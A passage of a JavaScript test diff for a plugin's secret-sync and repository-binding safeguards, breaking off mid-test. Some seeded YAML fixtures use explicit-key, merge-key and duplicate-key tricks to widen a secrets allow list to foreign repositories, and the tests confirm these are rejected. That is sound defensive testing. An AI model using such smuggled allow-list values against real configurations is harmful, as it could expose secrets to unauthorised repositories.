+    // 1b. GitHub attach sync-api-token-only: missing ID -> REPO_STABLE_ID_MISSING (0 syncs); swapped ID B !== A -> REPO_STABLE_ID_MISMATCH (0 syncs); valid ID -> passes expectedRepoStableId
+    const runGhAttachSync = async ({ liveId, existingProfiles = [] }) => {
+      const syncCalls = [];
+      let vaultInits = 0;
+      const h = createBrainHarness({
+        kvInitial: { default_backend: 'github', profiles: structuredClone(existingProfiles) },
+        secretsInitial: fullSecretsReady,
+        nodeHandler: async (req) => {
+          if (req.method === 'vault/init_scope') {
+            vaultInits += 1;
+            return { ok: true, result: { ok: true } };
+          }
+          if (req.method === 'github/sync_secrets') {
+            syncCalls.push(structuredClone(req.params));
+            return { ok: true, result: { ok: true, synced: true, apiTokenSynced: true, apiTokenOnly: true, touchedArchiveKey: false } };
+          }
+          return { ok: true, result: { ok: true } };
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === 'https://api.github.com/repos/octo/att-gh') {
+            const payload = { private: true, default_branch: 'main', ...(liveId !== undefined ? { id: liveId } : {}) };
+            return { ok: true, status: 200, body: JSON.stringify(payload) };
+          }
+          if (u === 'https://api.github.com/repos/octo/att-gh/branches/main') return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
+          if (u.includes('/contents/.devcontainer/devcontainer.json')) return { ok: true, status: 200, body: JSON.stringify({ sha: shaA, content: ghDcB64 }) };
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+      const res = await rpcOf(h, 'ui/attach_existing_repo', {
+        backend: 'github',
+        repo: 'octo/att-gh',
+        profileId: 'p-att-gh',
+        secretAdoptionMode: 'sync-api-token-only',
+      });
+      return { res, syncCalls, vaultInits };
+    };
+
+    const ghMiss = await runGhAttachSync({ liveId: undefined });
+    assert.equal(ghMiss.res.ok, false);
+    assert.equal(ghMiss.res.errorCode, 'REPO_STABLE_ID_MISSING', 'P0: GitHub attach sync-api-token-only without ID MUST throw REPO_STABLE_ID_MISSING');
+    assert.equal(ghMiss.syncCalls.length, 0);
+    assert.equal(ghMiss.vaultInits, 0);
+
+    const ghDrift = await runGhAttachSync({
+      liveId: 980202,
+      existingProfiles: [{ id: 'p-att-gh', backend: 'github', repo: 'octo/att-gh', branch: 'main', repoStableId: '980101', vaultMode: 'inherit', vaultScope: 'default' }],
+    });
+    assert.equal(ghDrift.res.ok, false);
+    assert.equal(ghDrift.res.errorCode, 'REPO_STABLE_ID_MISMATCH', 'P0: GitHub attach sync-api-token-only with ID B !== existing A MUST throw REPO_STABLE_ID_MISMATCH');
+    assert.equal(ghDrift.syncCalls.length, 0);
+
+    const ghOk = await runGhAttachSync({ liveId: 980101 });
+    assert.equal(ghOk.res.ok, true, `P0: GitHub attach sync happy path failed: ${ghOk.res.error}`);
+    assert.equal(ghOk.syncCalls.length, 1);
+    assert.equal(ghOk.syncCalls[0].expectedRepoStableId, '980101');
+
+    // 1c. Direct Worker cnb/sync_secrets & github/sync_secrets refuse missing/non-scalar ID (REPO_STABLE_ID_MISSING) & live mismatch B !== A (REPO_STABLE_ID_MISMATCH) with 0 writes!
+    const tmpW8 = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-r8-p0-'));
+    const secBare8 = path.join(tmpW8, 'acme', 'secrets.git');
+    fs.mkdirSync(path.dirname(secBare8), { recursive: true });
+    execFileSync('git', ['init', '--bare', secBare8], { stdio: 'ignore' });
+    const cnbSrv8 = await startMockCnbPrivacyServer({ 'acme/secrets': 'sec-8', 'acme/att-cnb': 'cnb-live-B' });
+    const ghLog8 = path.join(tmpW8, 'gh-set.log');
+    const fakeGh8 = path.join(tmpW8, 'gh');
+    fs.writeFileSync(
+      fakeGh8,
+      `#!/bin/sh\nif [ "$1" = "api" ]; then\n  echo '{"id":980999,"private":true}'\n  exit 0\nfi\necho "$@" >> "${ghLog8}"\nexit 0\n`,
+      { mode: 0o755 },
+    );
+    const bag8 = { cnb_git_token: 'cnb-r8-tok', gateway_sync_token: 'gw-r8-tok-1234567890abcdef', github_sync_pat: 'ghp_r8test1234567890' };
+    try {
+      for (const badId of [undefined, '', '   ', {}, ['id']]) {
+        await assert.rejects(
+          () => workerMod.handleRpcMethod('cnb/sync_secrets', {
+            action: 'sync', secretsRepo: 'acme/secrets', secretsFile: 'r8.yml', allowSlugs: ['acme/att-cnb'],
+            runnerRepo: 'acme/att-cnb', expectedRunnerRepoStableId: badId, apiTokenOnly: true,
+            _testApiEndpoint: cnbSrv8.endpoint, _testGitBaseUrl: `file://${tmpW8}`, _testSkipAnonymousCheck: true,
+          }, { secrets: bag8 }),
+          (err) => err?.code === 'REPO_STABLE_ID_MISSING',
+        );
+        await assert.rejects(
+          () => workerMod.handleRpcMethod('github/sync_secrets', {
+            repo: 'octo/att-gh', expectedRepoStableId: badId, apiTokenOnly: true, _testGhBin: fakeGh8,
+          }, { secrets: bag8 }),
+          (err) => err?.code === 'REPO_STABLE_ID_MISSING',
+        );
+      }
+      await assert.rejects(
+        () => workerMod.handleRpcMethod('cnb/sync_secrets', {
+          action: 'sync', secretsRepo: 'acme/secrets', secretsFile: 'r8.yml', allowSlugs: ['acme/att-cnb'],
+          runnerRepo: 'acme/att-cnb', expectedRunnerRepoStableId: 'cnb-expect-A', apiTokenOnly: true,
+          _testApiEndpoint: cnbSrv8.endpoint, _testGitBaseUrl: `file://${tmpW8}`, _testSkipAnonymousCheck: true,
+        }, { secrets: bag8 }),
+        (err) => err?.code === 'REPO_STABLE_ID_MISMATCH',
+      );
+      await assert.rejects(
+        () => workerMod.handleRpcMethod('github/sync_secrets', {
+          repo: 'octo/att-gh', expectedRepoStableId: '980101', apiTokenOnly: true, _testGhBin: fakeGh8,
+        }, { secrets: bag8 }),
+        (err) => err?.code === 'REPO_STABLE_ID_MISMATCH',
+      );
+      assert.equal(execFileSync('git', ['--git-dir', secBare8, 'for-each-ref'], { encoding: 'utf8' }).trim(), '', 'P0: 0 CNB secrets commits');
+      assert.equal(fs.existsSync(ghLog8), false, 'P0: 0 gh secret set calls');
+    } finally {
+      await cnbSrv8.close();
+      fs.rmSync(tmpW8, { recursive: true, force: true });
+    }
+  }
+
+  // -------------------------------------------------------------------------
+  // 2. P1: GitHub BOTH new-profile KV commit paths persist lastTemplateSha atomically;
+  //    legacy empty-KV-SHA profile freezes durably via initOpId match;
+  //    concurrent mismatch returning false reports templateDriftFrozen: false truthfully!
+  // -------------------------------------------------------------------------
+  {
+    // 2a. GitHub deferred-pending new-profile path (auto-bootstrap) AND normal manual path BOTH persist lastTemplateSha in same KV commit!
+    for (const [modeLabel, deferPending, putSha] of [
+      ['deferred-pending', true, shaA],
+      ['normal-manual', false, shaB],
+    ]) {
+      const repoLeaf = `gh-sha-${modeLabel}`;
+      const fullSlug = `octo/${repoLeaf}`;
+      const hGhNew = createBrainHarness({
+        kvInitial: { default_backend: 'github', profiles: [] },
+        secretsInitial: fullSecretsReady,
+        nodeHandler: async (req) => {
+          if (req.method === 'github/sync_secrets') {
+            return { ok: true, result: { ok: true, synced: true, apiTokenSynced: true, status: 'synced', needsManualSecrets: true, items: { apiToken: 'synced', archiveKey: 'pending' } } };
+          }
+          return { ok: true, result: { ok: true } };
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          const m = String(req.method || 'GET').toUpperCase();
+          if (u === `https://api.github.com/repos/${fullSlug}` && m === 'GET') return { ok: true, status: 404, body: '{}' };
+          if (u === 'https://api.github.com/user' && m === 'GET') return { ok: true, status: 200, body: JSON.stringify({ login: 'octo' }) };
+          if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+            return { ok: true, status: 201, body: JSON.stringify({ id: 980501, full_name: fullSlug, private: true, default_branch: 'main' }) };
+          }
+          if (u.includes('/contents/.gitignore') && m === 'GET') return { ok: true, status: 404, body: '{}' };
+          if (u.includes('/contents/.gitignore') && m === 'PUT') return { ok: true, status: 201, body: JSON.stringify({ content: { path: '.gitignore' } }) };
+          if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') return { ok: true, status: 404, body: '{}' };
+          if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+            return { ok: true, status: 201, body: JSON.stringify({ content: { sha: putSha } }) };
+          }
+          if (u.includes('/codespaces/machines')) return { ok: true, status: 200, body: JSON.stringify({ machines: [{ name: 'standardLinux32gb', cpus: 4 }] }) };
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+      const rGhNew = await rpcOf(hGhNew, 'ui/init_repo', {
+        backend: 'github',
+        owner: 'octo',
+        repoName: repoLeaf,
+        profileId: `p-${repoLeaf}`,
+        ...(deferPending ? { deferGithubSecretsToPending: true, createOnlyNewRepo: true } : {}),
+      });
+      assert.equal(rGhNew.ok, true, `P1 GitHub ${modeLabel} init failed: ${rGhNew.error}`);
+      const savedProf = hGhNew.getKv().profiles.find((p) => p.id === `p-${repoLeaf}`);
+      assert.ok(savedProf);
+      assert.equal(savedProf.lastTemplateSha, putSha, `P1: GitHub ${modeLabel} path MUST persist lastTemplateSha in the same KV commit`);
+      if (deferPending) {
+        assert.equal(savedProf.pendingSecretsSync?.required, true);
+      }
+    }
+
+    // 2b. Legacy KV profile missing lastTemplateSha while journal holds runnerTemplateSha=shaA:
+    //     remote template 404 -> durably freezes KV (templateDriftFrozen===true) AND reports details.templateDriftFrozen===true!
+    // 2c. Concurrent swap causing conditional freeze to miss (return false) -> reports details.templateDriftFrozen===false truthfully!
+    const tmpP1Home = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-r8-p1-'));
+    const prevHomeP1 = process.env.CLOUDDIVE_PLUGIN_HOME;
+    process.env.CLOUDDIVE_PLUGIN_HOME = tmpP1Home;
+    try {
+      const scopeLegacy = 'sc-r8-legacy-gh';
+      const initLeg = await workerMod.handleRpcMethod(
+        'vault/init_scope',
+        {
+          scope: scopeLegacy,
+          mode: 'file-encrypted',
+          ownerProfileId: 'p-r8-legacy',
+          createOnly: true,
+          initialSecrets: { github_token: 'ghp_r8legacy1234567890' },
+          initJournal: {
+            ownerProfileId: 'p-r8-legacy',
+            boundBackend: 'github',
+            boundRepo: 'octo/r8-legacy',
+            repoStableId: '980401',
+            repoExistsNow: true,
+            runnerRepoCreateState: 'not_needed',
+            remoteSideEffectOccurred: true,
+            createdRunnerRepo: false,
+            allowArchiveKeyInit: false,
+            targetBranch: 'main',
+            emptyRepoConfirmed: false,
+          },
+        },
+        {},
+      );
+      await workerMod.handleRpcMethod(
+        'vault/update_init_journal',
+        {
+          scope: scopeLegacy,
+          initOpId: initLeg.initOpId,
+          generation: initLeg.generation,
+          leaseToken: initLeg.leaseToken,
+          patch: { runnerTemplateSha: shaA, steps: { runnerRepo: true, bootstrapped: true, secretsManualRequired: true, kvCommitted: true } },
+        },
+        {},
+      );
+      await workerMod.handleRpcMethod(
+        'vault/mark_scope_ready',
+        {
+          scope: scopeLegacy,
+          ownerProfileId: 'p-r8-legacy',
+          initOpId: initLeg.initOpId,
+          generation: initLeg.generation,
+          leaseToken: initLeg.leaseToken,
+          kvInitOpId: initLeg.initOpId,
+        },
+        {},
+      );
+
+      // Subcase 2b: KV profile has NO lastTemplateSha, exact matching (profileId, repo, repoStableId='980401', branch='main', initOpId)
+      const hLegacyFreeze = createBrainHarness({
+        kvInitial: {
+          default_backend: 'github',
+          defaultProfileId: 'p-r8-legacy',
+          profiles: [{
+            id: 'p-r8-legacy', label: 'Legacy GH', backend: 'github', repo: 'octo/r8-legacy', branch: 'main',
+            port: 18866, repoStableId: '980401', initOpId: initLeg.initOpId,
+            vaultMode: 'isolated', vaultScope: scopeLegacy, secretBindingVerified: false,
+          }],
+        },
+        nodeHandler: async (req) => {
+          if (req.method === 'vault/proxy_fetch') {
+            const u = String(req.params?.url || '');
+            if (u === 'https://api.github.com/repos/octo/r8-legacy') {
+              return { ok: true, result: { status: 200, body: JSON.stringify({ id: 980401, full_name: 'octo/r8-legacy', private: true, default_branch: 'main' }) } };
+            }
+            if (u.includes('/contents/.devcontainer/devcontainer.json')) {
+              return { ok: true, result: { status: 404, body: JSON.stringify({ message: 'Not Found' }) } };
+            }
+            return { ok: true, result: { status: 404, body: '{}' } };
+          }
+          try {
+            return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+          } catch (err) {
+            return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+          }
+        },
+        fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+      });
+
+      const rLegFreeze = await rpcOf(hLegacyFreeze, 'ui/init_repo', {
+        backend: 'github', owner: 'octo', repoName: 'r8-legacy', profileId: 'p-r8-legacy',
+        vaultMode: 'isolated', vaultScope: scopeLegacy, vaultPlatformToken: 'ghp_r8legacy1234567890',
+      });
+      assert.equal(rLegFreeze.ok, false);
+      assert.equal(rLegFreeze.errorCode, 'REPO_TEMPLATE_DRIFT');
+      assert.equal(rLegFreeze.details?.templateDriftFrozen, true, 'P1: Legacy empty-KV-SHA freeze MUST succeed & report templateDriftFrozen: true');
+      assert.equal(hLegacyFreeze.getKv().profiles[0].templateDriftFrozen, true, 'P1: Legacy KV profile MUST be durably frozen on disk');
+
+      // Subcase 2c: Concurrent profile swap right when template GET 404 arrives -> conditional freeze misses (returns false) ->
+      // KV profile B stays unfrozen AND error details MUST truthfully report templateDriftFrozen: false!
+      let kvSwapMem = {
+        default_backend: 'github',
+        defaultProfileId: 'p-r8-legacy',
+        profiles: [{
+          id: 'p-r8-legacy', label: 'Legacy GH', backend: 'github', repo: 'octo/r8-legacy', branch: 'main',
+          port: 18866, repoStableId: '980401', initOpId: initLeg.initOpId,
+          vaultMode: 'isolated', vaultScope: scopeLegacy, secretBindingVerified: false,
+        }],
+      };
+      const hConcMiss = createBrainHarness({
+        kvInitial: kvSwapMem,
+        kvFetchOverride: async (init) => {
+          if (init.method === 'PUT') {
+            kvSwapMem = JSON.parse(init.body);
+            return { ok: true, status: 204, json: async () => ({}) };
+          }
+          return { ok: true, status: 200, json: async () => structuredClone(kvSwapMem) };
+        },
+        nodeHandler: async (req) => {
+          if (req.method === 'vault/proxy_fetch') {
+            const u = String(req.params?.url || '');
+            if (u === 'https://api.github.com/repos/octo/r8-legacy') {
+              return { ok: true, result: { status: 200, body: JSON.stringify({ id: 980401, full_name: 'octo/r8-legacy', private: true, default_branch: 'main' }) } };
+            }
+            if (u.includes('/contents/.devcontainer/devcontainer.json')) {
+              // Simulate concurrent delete+recreate into new profile B (new repoStableId & new initOpId) right before freeze CAS runs!
+              kvSwapMem.profiles[0] = {
+                ...kvSwapMem.profiles[0],
+                repoStableId: '980999',
+                initOpId: 'init-recreated-B',
+                lastTemplateSha: shaB,
+                templateDriftFrozen: false,
+              };
+              return { ok: true, result: { status: 404, body: JSON.stringify({ message: 'Not Found' }) } };
+            }
+            return { ok: true, result: { status: 404, body: '{}' } };
+          }
+          try {
+            return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+          } catch (err) {
+            return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+          }
+        },
+        fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+      });
+
+      const rConcMiss = await rpcOf(hConcMiss, 'ui/init_repo', {
+        backend: 'github', owner: 'octo', repoName: 'r8-legacy', profileId: 'p-r8-legacy',
+        vaultMode: 'isolated', vaultScope: scopeLegacy, vaultPlatformToken: 'ghp_r8legacy1234567890',
+      });
+      assert.equal(rConcMiss.ok, false);
+      assert.equal(rConcMiss.errorCode, 'REPO_TEMPLATE_DRIFT');
+      assert.equal(
+        rConcMiss.details?.templateDriftFrozen,
+        false,
+        'P1: When conditional freeze CAS returns false, error details MUST truthfully report templateDriftFrozen: false (NEVER true)',
+      );
+      assert.equal(kvSwapMem.profiles[0].templateDriftFrozen, false, 'P1: Recreated profile B MUST stay unfrozen');
+    } finally {
+      if (prevHomeP1 === undefined) delete process.env.CLOUDDIVE_PLUGIN_HOME;
+      else process.env.CLOUDDIVE_PLUGIN_HOME = prevHomeP1;
+      fs.rmSync(tmpP1Home, { recursive: true, force: true });
+    }
+  }
+});
+
+test('v0.6.0 Group 18 (Astra Round 9 Final Closure — Residual P0 & P1 Suites): CNB opCnbSyncSecrets strictly binds allow_slugs to exact verified [runnerRepo] and refuses wildcard/foreign/extra requests & pre-existing broad/wildcard/duplicate/empty allow_slugs with 0 commits, and GitHub new-profile PUT strictly requires non-truncated 40/64-hex content.sha (DEVCONTAINER_SHA_MISSING: 0 syncs, 0 profile commit, 0 retry PUTs, steps.bootstrapped!=true)', async () => {
+  const rpcOf = (h, method, params) => {
+    const ch = new h.FakeBroadcastChannel('clouddive-plugin-v1');
+    return new Promise((resolve) => {
+      const reqId = `g18-${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
+      ch.onmessage = (ev) => {
+        if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data);
+      };
+      ch.postMessage({ type: 'rpc-call', reqId, method, params });
+    });
+  };
+  const fullSecretsReady = [
+    { key: 'cnb_token', saved: true },
+    { key: 'cnb_git_token', saved: true },
+    { key: 'github_token', saved: true },
+    { key: 'github_sync_pat', saved: true },
+    { key: 'clouddive_api_token', saved: true, tail: '3333' },
+    { key: 'gateway_sync_token', saved: true, tail: '3333' },
+    { key: 'archive_key', saved: true },
+  ];
+
+  // -------------------------------------------------------------------------
+  // 1. Residual P0: opCnbSyncSecrets strictly binds allowSlugs to exact [runnerRepo]
+  //    AND rejects pre-existing files with wildcard / extra / duplicate / empty / missing allow_slugs (0 commits!)
+  // -------------------------------------------------------------------------
+  {
+    const tmpR9 = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-r9-p0-'));
+    const secBare = path.join(tmpR9, 'acme', 'secrets.git');
+    fs.mkdirSync(path.dirname(secBare), { recursive: true });
+    execFileSync('git', ['init', '--bare', secBare], { stdio: 'ignore' });
+    const fileBase = `file://${tmpR9}`;
+    const cnbSrv9 = await startMockCnbPrivacyServer({ 'acme/secrets': 'sec-r9', 'acme/my-desk': 'desk-r9' });
+    const bag9 = {
+      cnb_git_token: 'cnb-tok-r9-123456',
+      gateway_sync_token: 'gw-tok-r9-1234567890abcdef',
+      archive_key: 'ak-r9-1234567890abcdef',
+    };
+
+    try {
+      // 1a. Bad requested allowSlugs -> 0 commits in bare secrets repo!
+      for (const [label, badSlugs, expectCode] of [
+        ['wildcard org/*', ['acme/*'], 'UNVERIFIED_ALLOW_SLUG'],
+        ['wildcard *', ['*'], 'UNVERIFIED_ALLOW_SLUG'],
+        ['wildcard ?', ['acme/my-des?'], 'UNVERIFIED_ALLOW_SLUG'],
+        ['foreign repo', ['acme/other'], 'UNVERIFIED_ALLOW_SLUG'],
+        ['extra unverified repo', ['acme/my-desk', 'acme/extra'], 'UNVERIFIED_ALLOW_SLUG'],
+        ['empty list', [], 'INVALID_ALLOW_SLUGS'],
+        ['blank entry', ['acme/my-desk', '   '], 'INVALID_ALLOW_SLUGS'],
+      ]) {
+        await assert.rejects(
+          () =>
+            workerMod.handleRpcMethod(
+              'cnb/sync_secrets',
+              {
+                action: 'sync',
+                secretsRepo: 'acme/secrets',
+                secretsFile: 'fresh.yml',
+                allowSlugs: badSlugs,
+                runnerRepo: 'acme/my-desk',
+                expectedRunnerRepoStableId: 'desk-r9',
+                apiTokenOnly: true,
+                _testApiEndpoint: cnbSrv9.endpoint,
+                _testGitBaseUrl: fileBase,
+                _testSkipAnonymousCheck: true,
+              },
+              { secrets: bag9 },
+            ),
+          (err) => err?.code === expectCode,
+          `P0: bad allowSlugs (${label}) MUST reject ${expectCode}`,
+        );
+      }
+      assert.equal(
+        execFileSync('git', ['--git-dir', secBare, 'for-each-ref'], { encoding: 'utf8' }).trim(),
+        '',
+        'P0: All rejected requested allowSlugs MUST produce 0 commits',
+      );
+
+      // 1b. Pre-seed existing files with broad/wildcard/duplicate/empty/missing allow_slugs directly into bare repo
+      const seedDir = path.join(tmpR9, 'seed');
+      execFileSync('git', ['init', seedDir], { stdio: 'ignore' });
+      execFileSync('git', ['config', 'user.email', 'test@local'], { cwd: seedDir });
+      execFileSync('git', ['config', 'user.name', 'Test'], { cwd: seedDir });
+      execFileSync('git', ['checkout', '-B', 'main'], { cwd: seedDir });
+      fs.writeFileSync(path.join(seedDir, 'wild-existing.yml'), 'allow_slugs: ["acme/*"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'broad-existing.yml'), 'allow_slugs: ["acme/my-desk", "acme/extra"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'dup-existing.yml'), 'allow_slugs: ["acme/my-desk"]\nallow_slugs: ["acme/other"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'empty-existing.yml'), 'allow_slugs: []\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'no-allow-existing.yml'), 'CLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      // Round 10 P0: Explicit YAML key `? allow_slugs\n: ["acme/other"]` + anchors/merge/dup-root/nested-indent
+      fs.writeFileSync(path.join(seedDir, 'explicit-key.yml'), 'allow_slugs: ["acme/my-desk"]\n? allow_slugs\n: ["acme/other"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'anchor-val.yml'), 'allow_slugs: ["acme/my-desk"]\nCLOUDDIVE_API_TOKEN: &anc "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'merge-key.yml'), 'allow_slugs: ["acme/my-desk"]\n<<: *base\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      fs.writeFileSync(path.join(seedDir, 'dup-token.yml'), 'allow_slugs: ["acme/my-desk"]\nCLOUDDIVE_API_TOKEN: "old-1"\nCLOUDDIVE_API_TOKEN: "old-2"\n');
+      fs.writeFileSync(path.join(seedDir, 'nested-indent.yml'), 'allow_slugs: ["acme/my-desk"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n  extra: nested\n');
+      fs.writeFileSync(path.join(seedDir, 'exact-existing.yml'), 'allow_slugs: ["acme/my-desk"]\nCLOUDDIVE_API_TOKEN: "old-tok-1234567890"\n');
+      execFileSync('git', ['add', '.'], { cwd: seedDir });
+      execFileSync('git', ['commit', '-m', 'seed existing secrets files'], { cwd: seedDir, stdio: 'ignore' });
+      execFileSync('git', ['remote', 'add', 'origin', secBare], { cwd: seedDir });
+      execFileSync('git', ['push', 'origin', 'HEAD:refs/heads/main'], { cwd: seedDir, stdio: 'ignore' });
+
+      const headBefore = execFileSync('git', ['--git-dir', secBare, 'rev-parse', 'refs/heads/main'], { encoding: 'utf8' }).trim();
+      for (const badFile of [
+        'wild-existing.yml',
+        'broad-existing.yml',
+        'dup-existing.yml',
+        'empty-existing.yml',
+        'no-allow-existing.yml',
+        'explicit-key.yml',
+        'anchor-val.yml',
+        'merge-key.yml',
+        'dup-token.yml',
+        'nested-indent.yml',
+      ]) {
+        await assert.rejects(
+          () =>
+            workerMod.handleRpcMethod(
+              'cnb/sync_secrets',
+              {
+                action: 'sync',
+                secretsRepo: 'acme/secrets',
+                secretsFile: badFile,
+                allowSlugs: ['acme/my-desk'],
+                runnerRepo: 'acme/my-desk',
+                expectedRunnerRepoStableId: 'desk-r9',
+                apiTokenOnly: true,
+                _testApiEndpoint: cnbSrv9.endpoint,
+                _testGitBaseUrl: fileBase,
+                _testSkipAnonymousCheck: true,
+              },
+              { secrets: bag9 },
+            ),
+          (err) => err?.code === 'EXISTING_BROAD_ALLOW_SLUGS_FORBIDDEN',
+          `P0: existing file ${badFile} with broad/wildcard/dup/empty allow_slugs MUST throw EXISTING_BROAD_ALLOW_SLUGS_FORBIDDEN`,
+        );
+      }
+      const headAfterRejects = execFileSync('git', ['--git-dir', secBare, 'rev-parse', 'refs/heads/main'], { encoding: 'utf8' }).trim();
+      assert.equal(headAfterRejects, headBefore, 'P0: Rejecting broad existing files MUST produce 0 commits & 0 pushes');
+
+      // Positive control: existing exact single-repo file updates token cleanly!
+      const okExact = await workerMod.handleRpcMethod(
+        'cnb/sync_secrets',
+        {
+          action: 'sync',
+          secretsRepo: 'acme/secrets',
+          secretsFile: 'exact-existing.yml',
+          allowSlugs: ['acme/my-desk'],
+          runnerRepo: 'acme/my-desk',
+          expectedRunnerRepoStableId: 'desk-r9',
+          apiTokenOnly: true,
+          _testApiEndpoint: cnbSrv9.endpoint,
+          _testGitBaseUrl: fileBase,
+          _testSkipAnonymousCheck: true,
+        },
+        { secrets: bag9 },
+      );
+      assert.equal(okExact.ok, true);
+      assert.equal(okExact.synced, true);
+      assert.equal(okExact.updated, true);
+    } finally {
+      await cnbSrv9.close();
+      fs.rmSync(tmpR9, { recursive: true, force: true });
+    }
+  }
+
+  // -------------------------------------------------------------------------
+  // 2. Residual P1: GitHub new-profile PUT 201 with path-only / invalid SHA / truncated:true
+  //    MUST throw DEVCONTAINER_SHA_MISSING across BOTH deferred-pending & normal paths
+  //    (0 retry PUTs, 0 secret syncs, 0 profile commit, journal steps.bootstrapped !== true)!
+  // -------------------------------------------------------------------------
+  {
+    const goodSha = '9'.repeat(40);
+    for (const [pathLabel, deferPending] of [
+      ['deferred-pending', true],
+      ['normal-manual', false],
+    ]) {
+      for (const [badLabel, putReply] of [
+        ['path-only', { ok: true, status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json' } }) }],
+        ['invalid-sha', { ok: true, status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json', sha: 'bad-sha-not-hex' } }) }],
+        ['truncated-resp', { ok: true, status: 201, truncated: true, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json', sha: goodSha } }) }],
+      ]) {
+        const repoLeaf = `gh-badsha-${pathLabel}-${badLabel}`;
+        const fullSlug = `octo/${repoLeaf}`;
+        let dcPutCount = 0;
+        let ghSyncCount = 0;
+        const hBad = createBrainHarness({
+          kvInitial: { default_backend: 'github', profiles: [] },
+          secretsInitial: fullSecretsReady,
+          nodeHandler: async (req) => {
+            if (req.method === 'github/sync_secrets') ghSyncCount += 1;
+            return { ok: true, result: { ok: true } };
+          },
+          fetchHandler: async (req) => {
+            const u = String(req.url || '');
+            const m = String(req.method || 'GET').toUpperCase();
+            if (u === `https://api.github.com/repos/${fullSlug}` && m === 'GET') return { ok: true, status: 404, body: '{}' };
+            if (u === 'https://api.github.com/user' && m === 'GET') return { ok: true, status: 200, body: JSON.stringify({ login: 'octo' }) };
+            if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+              return { ok: true, status: 201, body: JSON.stringify({ id: 990101, full_name: fullSlug, private: true, default_branch: 'main' }) };
+            }
+            if (u.includes('/contents/.gitignore') && m === 'GET') return { ok: true, status: 404, body: '{}' };
+            if (u.includes('/contents/.gitignore') && m === 'PUT') return { ok: true, status: 201, body: JSON.stringify({ content: { path: '.gitignore' } }) };
+            if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') return { ok: true, status: 404, body: '{}' };
+            if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+              dcPutCount += 1;
+              return putReply;
+            }
+            return { ok: true, status: 404, body: '{}' };
+          },
+        });
+        const rBad = await rpcOf(hBad, 'ui/init_repo', {
+          backend: 'github',
+          owner: 'octo',
+          repoName: repoLeaf,
+          profileId: `p-${repoLeaf}`,
+          ...(deferPending ? { deferGithubSecretsToPending: true, createOnlyNewRepo: true } : {}),
+        });
+        assert.equal(rBad.ok, false, `P1 (${pathLabel}/${badLabel}): MUST fail closed`);
+        assert.equal(rBad.errorCode, 'DEVCONTAINER_SHA_MISSING', `P1 (${pathLabel}/${badLabel}): expected DEVCONTAINER_SHA_MISSING, got ${rBad.errorCode}`);
+        assert.equal(dcPutCount, 1, `P1 (${pathLabel}/${badLabel}): MUST NOT blindly retry PUT`);
+        assert.equal(ghSyncCount, 0, `P1 (${pathLabel}/${badLabel}): MUST execute 0 github/sync_secrets calls`);
+        assert.equal(hBad.getKv().profiles.length, 0, `P1 (${pathLabel}/${badLabel}): MUST commit 0 profiles without lastTemplateSha`);
+      }
+    }
+
+    // Isolated-scope GitHub new-repo PUT 201 missing content.sha -> journal stays pending & steps.bootstrapped !== true!
+    const tmpIsoR9 = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-r9-p1-iso-'));
+    const prevHomeR9 = process.env.CLOUDDIVE_PLUGIN_HOME;
+    process.env.CLOUDDIVE_PLUGIN_HOME = tmpIsoR9;
+    try {
+      let isoPutCount = 0;
+      let isoSyncCount = 0;
+      const hIsoBad = createBrainHarness({
+        kvInitial: { default_backend: 'github', profiles: [] },
+        nodeHandler: async (req) => {
+          if (req.method === 'vault/proxy_fetch') {
+            const u = String(req.params?.url || '');
+            const m = String(req.params?.method || 'GET').toUpperCase();
+            if (u === 'https://api.github.com/repos/octo/gh-iso-nosha' && m === 'GET') return { ok: true, result: { status: 404, body: '{}' } };
+            if (u === 'https://api.github.com/user' && m === 'GET') return { ok: true, result: { status: 200, body: JSON.stringify({ login: 'octo' }) } };
+            if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+              return { ok: true, result: { status: 201, body: JSON.stringify({ id: 990202, full_name: 'octo/gh-iso-nosha', private: true, default_branch: 'main' }) } };
+            }
+            if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') return { ok: true, result: { status: 404, body: '{}' } };
+            if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+              isoPutCount += 1;
